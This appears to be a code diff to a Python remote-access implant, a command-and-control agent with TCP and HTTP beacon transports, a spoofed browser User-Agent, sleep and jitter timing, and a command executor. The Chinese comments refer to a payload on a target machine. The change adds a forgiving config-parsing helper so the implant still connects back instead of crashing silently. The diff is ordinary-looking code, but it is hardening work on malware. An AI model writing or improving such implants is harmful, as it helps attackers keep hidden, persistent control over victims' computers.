@@ -62,6 +62,30 @@ CHUNK = 48 * 1024
 # 笔记本休眠唤醒后 NAT 表项已被回收，对端收不到也发不出，本端 recv 永远阻塞）。
 READ_TIMEOUT = 180
 
+
+def cfg_int(cfg, key, default):
+    """从配置里取一个整数，取不到就用默认值。
+
+    载荷的 cfg 是构建时按模板拼出来的，正常情况类型都对。但目标机上
+    存在两种会把它搞坏的情况：一是运维手工改过嵌入的 JSON（把 port 写成
+    字符串、把 sleep 写成 "30s"），二是 shell 脚本拼接时多带了空格或引号。
+    裸 int() 遇到这些直接抛 ValueError，而这段代码跑在连接建立之前，
+    一抛就是整个载荷起不来——目标机上什么日志都留不下，只能看到一个
+    进程闪一下就没了。
+
+    宁可退化成默认值上线，也不要因为一个字段格式不对彻底失联。
+    """
+    v = cfg.get(key, default)
+    if isinstance(v, bool):
+        return int(v)
+    if isinstance(v, int):
+        return v
+    try:
+        return int(str(v).strip())
+    except (TypeError, ValueError):
+        return int(default)
+
+
 # 命令说明表。原来是整块静态字符串，`help <命令>` 只能按行做子串匹配，
 # 想查一个命令得从几十行里翻。改成表之后一处定义两处用：
 #   help          按分组渲染全量
@@ -225,7 +249,7 @@ class TcpTransport(Transport):
         self.send_lock = threading.Lock()
 
     def connect(self):
-        host, port = self.cfg["host"], int(self.cfg["port"])
+        host, port = self.cfg["host"], cfg_int(self.cfg, "port", 0)
         raw = socket.create_connection((host, port), timeout=20)
         # 关键：不要 settimeout(None)。
         #
@@ -236,7 +260,7 @@ class TcpTransport(Transport):
         # 保留有界超时，超时抛 socket.timeout，读线程据此断开重连。
         # 值取 READ_TIMEOUT 并按心跳周期放大：sleep 越大允许静默越久，
         # 下限 READ_TIMEOUT，上限 900s。
-        _sleep = int(self.cfg.get("sleep", 5) or 5)
+        _sleep = cfg_int(self.cfg, "sleep", 5) or 5
         self._read_timeout = min(900, max(READ_TIMEOUT, _sleep * 3 + 60))
         raw.settimeout(self._read_timeout)
         try:
@@ -341,7 +365,7 @@ class HttpTransport(Transport):
         super().__init__(cfg, psk)
         self.scheme = "https" if cfg.get("transport") == "https" else "http"
         self.host = cfg["host"]
-        self.port = int(cfg["port"])
+        self.port = cfg_int(cfg, "port", 0)
         self.base = "%s://%s:%d" % (self.scheme, self.host, self.port)
         self.ua = cfg.get("user_agent") or (
             "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
@@ -1130,8 +1154,8 @@ class Agent:
         self.psk = derive_psk(base64.b64decode(cfg["server_pub"]),
                               base64.b64decode(cfg["build_token"]))
         self.executor = Executor(cfg)
-        self.sleep = int(cfg.get("sleep", 5))
-        self.jitter = int(cfg.get("jitter", 20))
+        self.sleep = cfg_int(cfg, "sleep", 5)
+        self.jitter = cfg_int(cfg, "jitter", 20)
         self.mode = cfg.get("mode", "session")
         self.running = True
         self.transport = None
